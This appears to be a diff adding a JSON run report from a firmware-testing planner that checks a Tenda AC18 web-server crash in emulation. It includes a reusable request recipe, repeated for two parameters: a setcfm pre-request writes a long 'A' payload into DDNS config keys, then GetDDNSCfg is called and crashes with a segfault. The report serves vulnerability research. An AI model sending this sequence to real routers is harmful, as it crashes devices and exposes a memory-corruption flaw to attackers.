@@ -1,0 +1,136 @@
+{
+  "schema": "mango-dynamic-planner/1",
+  "mode": "deterministic",
+  "folder": "runs/recipe-effect-20261224/planner-after",
+  "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18",
+  "rootfs": "/home/vboxuser/ac15-rootfs",
+  "arch": "armel",
+  "host": "192.168.0.1",
+  "port": 80,
+  "bootstrap_path": "/main.html",
+  "only": null,
+  "offset_enabled": false,
+  "steps": [
+    {
+      "step": 1,
+      "tool": "dyn",
+      "why": "动态队列尚未执行，先用现有 PoC 做动态验证；自动匹配 trigger_recipes: tenda-ac18-formgetsystoolddns-pre-request, tenda-ac18-formgetsystoolddns-pre-request",
+      "ok": true,
+      "error": "",
+      "summary": {
+        "runtime": "chroot+qemu-arm",
+        "counts": {
+          "crash": 2,
+          "no-crash": 0,
+          "no-listener": 0,
+          "not-run": 0,
+          "env-broken": 0,
+          "exec-confirmed": 0
+        },
+        "verdicts": {
+          "dynamic_confirmed": 0,
+          "dynamic_crash": 2,
+          "dynamic_unverified": 0,
+          "dynamic_no_crash": 0
+        },
+        "report_json": null,
+        "report_md": null
+      },
+      "recipe_hints": [
+        {
+          "chain_index": 1,
+          "function": "formGetSysToolDDNS",
+          "source_param": "adv.ddns1.type",
+          "match_reason": "handler+source",
+          "recipes": [
+            {
+              "id": "tenda-ac18-formgetsystoolddns-pre-request",
+              "cves": [
+                "CVE-2026-154141"
+              ],
+              "match": {
+                "handler": "formGetSysToolDDNS",
+                "source_param": "adv.ddns1.*",
+                "sink": "GetValue"
+              },
+              "transport": "http",
+              "request": {
+                "method": "POST",
+                "target": "/goform/GetDDNSCfg",
+                "pre_requests": [
+                  {
+                    "method": "POST",
+                    "path": "/goform/setcfm",
+                    "fields": {
+                      "save": "1",
+                      "name0": "{{source_param}}",
+                      "value0": "{{value}}"
+                    }
+                  }
+                ],
+                "executable": true
+              },
+              "evidence": {
+                "type": "dynamic_crash"
+              },
+              "preconditions": [
+                "用 setcfm 写入当前 adv.ddns1.* 配置键与当前 A 串 payload；后续 formGetSysToolDDNS 的 GetValue 才读到它。",
+                "原始单请求 fuzz 两次为 dynamic_no_crash；加 pre-request 后 64B payload 也触发 SIGSEGV，crash-confirm 3/3。"
+              ]
+            }
+          ]
+        },
+        {
+          "chain_index": 2,
+          "function": "formGetSysToolDDNS",
+          "source_param": "adv.ddns1.user",
+          "match_reason": "handler+source",
+          "recipes": [
+            {
+              "id": "tenda-ac18-formgetsystoolddns-pre-request",
+              "cves": [
+                "CVE-2026-154141"
+              ],
+              "match": {
+                "handler": "formGetSysToolDDNS",
+                "source_param": "adv.ddns1.*",
+                "sink": "GetValue"
+              },
+              "transport": "http",
+              "request": {
+                "method": "POST",
+                "target": "/goform/GetDDNSCfg",
+                "pre_requests": [
+                  {
+                    "method": "POST",
+                    "path": "/goform/setcfm",
+                    "fields": {
+                      "save": "1",
+                      "name0": "{{source_param}}",
+                      "value0": "{{value}}"
+                    }
+                  }
+                ],
+                "executable": true
+              },
+              "evidence": {
+                "type": "dynamic_crash"
+              },
+              "preconditions": [
+                "用 setcfm 写入当前 adv.ddns1.* 配置键与当前 A 串 payload；后续 formGetSysToolDDNS 的 GetValue 才读到它。",
+                "原始单请求 fuzz 两次为 dynamic_no_crash；加 pre-request 后 64B payload 也触发 SIGSEGV，crash-confirm 3/3。"
+              ]
+            }
+          ]
+        }
+      ],
+      "use_recipes": true
+    }
+  ],
+  "stop_reason": "步骤失败：达到最大步骤数 1",
+  "generated_at": 1798101713.3960161,
+  "elapsed": 4.81,
+  "note": "这是确定性规则 planner，不调用模型；结果仍受环境、载荷和单条链覆盖范围限制。",
+  "report_json": "runs/recipe-effect-20261224/planner-after/planner.json",
+  "report_md": "runs/recipe-effect-20261224/planner-after/planner.md"
+}
